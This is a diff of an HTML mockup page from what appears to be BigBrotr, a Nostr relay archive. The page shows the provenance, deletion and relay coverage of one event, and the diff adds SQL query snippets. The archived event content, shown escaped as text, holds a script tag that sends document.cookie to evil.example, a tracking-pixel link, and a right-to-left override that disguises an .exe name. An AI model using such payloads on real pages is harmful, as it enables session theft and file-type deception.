@@ -31,12 +31,12 @@
   <li><b>deleted</b> by its author on <span class="d"><span class="nowrap">2027-05-30</span></span></li>
 </ul>
 
-<div class="notice" style="margin-top:24px"><span class="mark state unknown"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-dots"/></svg></span><div><p><b>Provenance was off from <span class="nowrap">2027-05-18</span> 10:00 to <span class="nowrap">2027-05-22</span> 16:30 UTC.</b> This event was stored in that time (insert day <span class="d"><span class="nowrap">2027-05-19</span></span>). Which relays had it then, and when, is <b>not recorded</b>. That is not "no relay": the sightings below are the ones recorded after provenance was on again.</p></div></div>
+<div class="notice"><span class="mark state unknown"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-dots"/></svg></span><div><p><b>Provenance was off from <span class="d"><span class="nowrap">2027-05-18</span> 10:00</span> to <span class="d"><span class="nowrap">2027-05-22</span> 16:30 UTC</span>.</b> This event was stored in that time (insert day <span class="d"><span class="nowrap">2027-05-19</span></span>). Which relays had it then, and when, is <b>not recorded</b>. That is not "no relay": the sightings below are the ones recorded after provenance was on again.</p></div></div>
 
 <section class="figs" aria-label="Provenance in short">
-  <div><p class="fig-label">First seen</p><p class="fig-num unk">not recorded</p><p class="fig-sub">provenance was off when it arrived</p></div>
-  <div><p class="fig-label">Seen on, since <span class="nowrap">2027-05-22</span> 16:30 UTC</p><p class="fig-num">2 <span class="unit">relays</span></p><p class="fig-sub">req <span class="d">1</span> · neg <span class="d">1</span> · a lower bound</p></div>
-  <div><p class="fig-label">Gone since</p><p class="fig-num">1 <span class="unit">relay</span></p><p class="fig-sub"><span class="d">nos.lol</span>, after the deletion</p></div>
+  <div><p class="fig-label">First seen</p><p class="fig-num unk"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-dots"/></svg>not recorded</p><p class="fig-sub">provenance was off when it arrived</p></div>
+  <div><p class="fig-label">Seen on, since <span class="d"><span class="nowrap">2027-05-22</span> 16:30 UTC</span></p><p class="fig-num">2<span class="unit">&nbsp;relays</span></p><p class="fig-sub"><span class="d">req 1</span> · <span class="d">neg 1</span> · a lower bound</p></div>
+  <div><p class="fig-label">Gone since</p><p class="fig-num">1<span class="unit">&nbsp;relay</span></p><p class="fig-sub"><span class="d">nos.lol</span>, after the deletion</p></div>
   <div><p class="fig-label">Coverage of <span class="d">2,104</span> collected relays</p>
     <ul class="lines">
       <li><span class="d">2</span><span class="state ok"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-full"/></svg>seen</span></li>
@@ -44,30 +44,33 @@
       <li><span class="d">2,071</span><span class="state unknown"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-dots"/></svg>unknown</span></li>
     </ul></div>
 </section>
-<div class="src"><span>bb.sighting</span><span>bb.session</span><span>as of <span class="nowrap">2027-06-03</span> 09:14:03 UTC</span><a href="/v1/events/9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4/sightings">JSON</a><span class="tag mock">mockup</span></div>
+<div class="src"><span>bb.sighting</span><span>bb.session</span><span>as of <span class="nowrap">2027-06-03</span> 09:14:03 UTC</span><a href="/v1/events/9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4/sightings">JSON</a><details><summary>SQL</summary><pre>SELECT presence, count() AS relays
+FROM bb.presence_of(id = '9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4', at = now())
+GROUP BY presence;</pre></details></div>
 
 <div class="grid">
   <section class="block c-7" id="content" aria-labelledby="h-content">
-    <div class="head"><h2 id="h-content">Content</h2><span class="aside">escaped text · <span class="d">177</span> bytes · links are not followed</span></div>
+    <div class="head"><h2 id="h-content">Content</h2><span class="aside">escaped text · <span class="q">177<span class="unit">&nbsp;bytes</span></span> · links are not followed</span></div>
     <div class="content">gm. New relay list below
 &lt;script&gt;fetch("<span class="ln">https://evil.example/c?</span>"+document.cookie)&lt;/script&gt;
 ![pic](<span class="ln">https://img.example/track.gif?u=1</span>)
 <span class="esc" title="right-to-left override">U+202E</span>txt.exe
 <span class="ln">https://relay-list.example/top100</span></div>
     <p class="content-meta">Shown as text: <span class="d">3</span> URLs, not links; no image is loaded. <span class="d">1</span> invisible character is shown by its code (<span class="esc">U+202E</span>, it reverses the text after it). Line breaks are kept.</p>
-    <div class="src"><span>bb.event</span><span>as of <span class="nowrap">2027-06-03</span> 09:14:03 UTC</span><a href="/v1/events/9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4">JSON</a></div>
+    <div class="src"><span>bb.event</span><span>as of <span class="nowrap">2027-06-03</span> 09:14:03 UTC</span><a href="/v1/events/9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4">JSON</a><details><summary>SQL</summary><pre>SELECT content, tags FROM bb.event_by_id(id = '9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4');</pre></details></div>
   </section>
 
   <section class="block c-5" id="version" aria-labelledby="h-version">
     <div class="head"><h2 id="h-version">Version</h2><span class="aside">every version is kept and marked</span></div>
     <dl class="facts">
       <dt>state</dt><dd class="w"><b>deleted</b><span class="note">the views show it as deleted; the row stays in the archive</span></dd>
-      <dt>by</dt><dd>kind 5 <span class="unit">event</span> <a href="/events/e1d2f0a4c7b9365e8d1f2a0c4b7e9d3615a8c2f0e4b7d9a1c3e5f7092b4d6e8f">e1d2f0a4…</a><span class="note">same author, created <span class="nowrap">2027-05-30</span> 08:00:12 UTC</span></dd>
+      <dt>by</dt><dd>kind 5<span class="unit">&nbsp;event</span> <a href="/events/e1d2f0a4c7b9365e8d1f2a0c4b7e9d3615a8c2f0e4b7d9a1c3e5f7092b4d6e8f">e1d2f0a4…</a><span class="note">same author, created <span class="d"><span class="nowrap">2027-05-30</span> 08:00:12 UTC</span></span></dd>
       <dt>replaced</dt><dd class="w">no <span class="muted">(kind 1 is not replaceable)</span></dd>
       <dt>expiration</dt><dd class="w">no tag</dd>
       <dt>insert day</dt><dd><span class="nowrap">2027-05-19</span></dd>
     </dl>
-    <div class="src"><span>bb.event</span><span>as of <span class="nowrap">2027-06-03</span> 09:14:03 UTC</span></div>
+    <div class="src"><span>bb.event</span><span>as of <span class="nowrap">2027-06-03</span> 09:14:03 UTC</span><a href="/v1/events/9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4">JSON</a><details><summary>SQL</summary><pre>SELECT kind, created_at, ins, deleted, expired
+FROM bb.event_by_id(id = '9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4');</pre></details></div>
   </section>
 </div>
 
@@ -80,30 +83,34 @@
       <table class="tbl rows">
         <thead><tr><th>Relay</th><th>Method</th><th>First seen, UTC</th><th>Session</th><th>Since then</th></tr></thead>
         <tbody>
-          <tr class="unrec"><td class="lead w" colspan="3"><span class="state unknown w"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-dots"/></svg><span class="nowrap">2027-05-18</span> 10:00 → <span class="nowrap">2027-05-22</span> 16:30: not recorded</span></td><td class="w br muted" colspan="2"><span>provenance was off; the event arrived in this time</span></td></tr>
-          <tr><td class="lead"><a href="/relays/wss/relay.primal.net">relay.primal.net</a></td><td class="r">req</td><td data-k="first seen"><span class="nowrap">2027-05-23</span> 03:12:44.100</td><td data-k="session">5,007,914</td><td class="w" data-k="since then">still there at the last audit, <span class="d"><span class="nowrap">2027-06-02</span></span></td></tr>
-          <tr><td class="lead"><a href="/relays/wss/nos.lol">nos.lol</a></td><td class="r">neg</td><td data-k="first seen"><span class="nowrap">2027-05-24</span> 11:40:02.551</td><td data-k="session">5,509,402</td><td class="w" data-k="since then"><span class="state down"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-ring"/></svg>gone</span> <span class="d"><span class="nowrap">2027-05-31</span> 04:10:37</span></td></tr>
+          <tr class="unrec"><td class="lead w" colspan="3"><span class="state unknown w"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-dots"/></svg><span class="d"><span class="nowrap">2027-05-18</span> 10:00</span> → <span class="d"><span class="nowrap">2027-05-22</span> 16:30</span>: not recorded</span></td><td class="w br muted" colspan="2"><span>provenance was off; the event arrived in this time</span></td></tr>
+          <tr><td class="lead"><a href="/relays/wss/relay.primal.net">relay.primal.net</a></td><td class="r">req</td><td data-k="first seen"><span class="nowrap">2027-05-23</span> 03:12:44.100</td><td data-k="session">5007914</td><td class="w" data-k="since then">still there at the last audit, <span class="d"><span class="nowrap">2027-06-02</span></span></td></tr>
+          <tr><td class="lead"><a href="/relays/wss/nos.lol">nos.lol</a></td><td class="r">neg</td><td data-k="first seen"><span class="nowrap">2027-05-24</span> 11:40:02.551</td><td data-k="session">5509402</td><td class="w" data-k="since then"><span class="state down"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-ring"/></svg>gone</span> <span class="d"><span class="nowrap">2027-05-31</span> 04:10:37</span></td></tr>
         </tbody>
       </table>
-      <div class="src"><span>bb.sighting</span><span>bb.transition</span><span>as of <span class="nowrap">2027-06-03</span> 09:14:03 UTC</span><a href="/v1/events/9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4/sightings">JSON</a></div>
+      <div class="src"><span>bb.sighting</span><span>bb.transition</span><span>as of <span class="nowrap">2027-06-03</span> 09:14:03 UTC</span><a href="/v1/events/9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4/sightings">JSON</a><details><summary>SQL</summary><pre>SELECT relay_url, method, first_seen
+FROM bb.sightings_of(id = '9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4')
+ORDER BY first_seen;</pre></details></div>
     </section>
 
-    <section class="block c-6" id="not-seen" aria-labelledby="h-notseen">
+    <section class="block c-7" id="not-seen" aria-labelledby="h-notseen">
       <div class="head"><h3 id="h-notseen"><span class="state none"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-ring"/></svg></span>Not seen <span class="n">31</span></h3><span class="aside">covered, and did not have it</span></div>
       <p class="say">Each of these relays ran a history or audit session after provenance was on again. The session asked for a window that holds <span class="d"><span class="nowrap">2027-05-19</span> 22:04:11 UTC</span> and ended <span class="d">ok</span> without this event.</p>
       <table class="tbl rows">
         <thead><tr><th>Relay</th><th>Session</th><th>Window, created_at, UTC</th><th>Outcome</th></tr></thead>
         <tbody>
-          <tr><td class="lead"><a href="/relays/wss/relay.snort.social">relay.snort.social</a></td><td class="r"><span class="muted">req</span> 6,512,377</td><td data-k="window"><span class="nowrap">05-19</span> 20:00 → <span class="nowrap">05-20</span> 02:00</td><td class="state ok"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-full"/></svg>ok</td></tr>
-          <tr><td class="lead"><a href="/relays/wss/nostr.wine">nostr.wine</a></td><td class="r"><span class="muted">req</span> 6,530,904</td><td data-k="window"><span class="nowrap">05-19</span> 18:00 → <span class="nowrap">05-20</span> 00:00</td><td class="state ok"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-full"/></svg>ok</td></tr>
-          <tr><td class="lead"><a href="/relays/wss/purplepag.es">purplepag.es</a></td><td class="r"><span class="muted">neg</span> 6,611,058</td><td data-k="window"><span class="nowrap">05-19</span> → <span class="nowrap">05-20</span></td><td class="state ok"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-full"/></svg>ok</td></tr>
+          <tr><td class="lead"><a href="/relays/wss/relay.snort.social">relay.snort.social</a></td><td class="r"><span class="muted">req</span> 6512377</td><td data-k="window"><span class="nowrap">2027-05-19</span> 20:00 → <span class="nowrap">2027-05-20</span> 02:00</td><td class="state ok"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-full"/></svg>ok</td></tr>
+          <tr><td class="lead"><a href="/relays/wss/nostr.wine">nostr.wine</a></td><td class="r"><span class="muted">req</span> 6530904</td><td data-k="window"><span class="nowrap">2027-05-19</span> 18:00 → <span class="nowrap">2027-05-20</span> 00:00</td><td class="state ok"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-full"/></svg>ok</td></tr>
+          <tr><td class="lead"><a href="/relays/wss/purplepag.es">purplepag.es</a></td><td class="r"><span class="muted">neg</span> 6611058</td><td data-k="window"><span class="nowrap">2027-05-19</span> → <span class="nowrap">2027-05-20</span></td><td class="state ok"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-full"/></svg>ok</td></tr>
         </tbody>
       </table>
-      <p class="more"><a href="/events/9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4/sightings?coverage=not_seen">Show all 31 relays</a></p>
-      <div class="src"><span>bb.session</span><span>as of <span class="nowrap">2027-06-03</span> 09:14:03 UTC</span><a href="/v1/events/9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4/sightings?coverage=not_seen">JSON</a></div>
+      <p class="more"><a href="/events/9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4/sightings?coverage=not_seen">Show all <span class="d">31</span> relays</a></p>
+      <div class="src"><span>bb.session</span><span>as of <span class="nowrap">2027-06-03</span> 09:14:03 UTC</span><a href="/v1/events/9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4/sightings?coverage=not_seen">JSON</a><details><summary>SQL</summary><pre>SELECT relay_url, presence, proof
+FROM bb.presence_of(id = '9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4', at = now())
+WHERE presence = 'absent';</pre></details></div>
     </section>
 
-    <section class="block c-6" id="unknown" aria-labelledby="h-unknown">
+    <section class="block c-5" id="unknown" aria-labelledby="h-unknown">
       <div class="head"><h3 id="h-unknown"><span class="state unknown"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-dots"/></svg></span>Unknown <span class="n">2,071</span></h3><span class="aside">BigBrotr cannot say</span></div>
       <table class="tbl dense">
         <thead><tr><th>Reason</th><th class="num">Relays</th><th>Meaning</th></tr></thead>
@@ -115,8 +122,11 @@
           <tr><td class="sub">encrypted_kind</td><td class="num sub">0</td><td></td></tr>
         </tbody>
       </table>
-      <p class="more"><a href="/events/9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4/sightings?coverage=unknown">Show all 2,071 relays</a></p>
-      <div class="src"><span>bb.session</span><span>as of <span class="nowrap">2027-06-03</span> 09:14:03 UTC</span></div>
+      <p class="more"><a href="/events/9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4/sightings?coverage=unknown">Show all <span class="d">2,071</span> relays</a></p>
+      <div class="src"><span>bb.session</span><span>as of <span class="nowrap">2027-06-03</span> 09:14:03 UTC</span><a href="/v1/events/9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4/sightings?coverage=unknown">JSON</a><details><summary>SQL</summary><pre>SELECT reason, count() AS relays
+FROM bb.presence_of(id = '9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4', at = now())
+WHERE presence = 'unknown'
+GROUP BY reason;</pre></details></div>
     </section>
 
     <section class="block" id="transitions" aria-labelledby="h-trans">
@@ -124,11 +134,14 @@
       <table class="tbl rows">
         <thead><tr><th>Relay</th><th>Transition</th><th>Detected, UTC</th><th>Session</th></tr></thead>
         <tbody>
-          <tr><td class="lead"><a href="/relays/wss/nos.lol">nos.lol</a></td><td class="state down r"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-ring"/></svg>gone</td><td data-k="detected"><span class="nowrap">2027-05-31</span> 04:10:37</td><td data-k="session">7,997,640 <span class="unit">audit, neg</span></td></tr>
+          <tr><td class="lead"><a href="/relays/wss/nos.lol">nos.lol</a></td><td class="state down r"><svg class="sign lens" viewBox="0 0 12 12" width="12" height="12" aria-hidden="true" focusable="false"><use href="#s-lens-ring"/></svg>gone</td><td data-k="detected"><span class="nowrap">2027-05-31</span> 04:10:37</td><td data-k="session">7997640<span class="unit">&nbsp;audit, neg</span></td></tr>
         </tbody>
       </table>
       <p class="cap">An audit asked nos.lol for the window of this event and the id was not in its set. <span class="d">relay.primal.net</span> still serves the deleted event.</p>
-      <div class="src"><span>bb.transition</span><span>as of <span class="nowrap">2027-06-03</span> 09:14:03 UTC</span></div>
+      <div class="src"><span>bb.transition</span><span>as of <span class="nowrap">2027-06-03</span> 09:14:03 UTC</span><a href="/v1/events/9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4/sightings">JSON</a><details><summary>SQL</summary><pre>SELECT relay_url, state, at, session
+FROM bb.transition
+WHERE id = '9e4a07c1b3d58f26a0e91c7b4d23f68e5a1c9d0b7e2f4a36c8d15b09e7a3f2c4'
+ORDER BY at;</pre></details></div>
     </section>
   </div>
 </section>
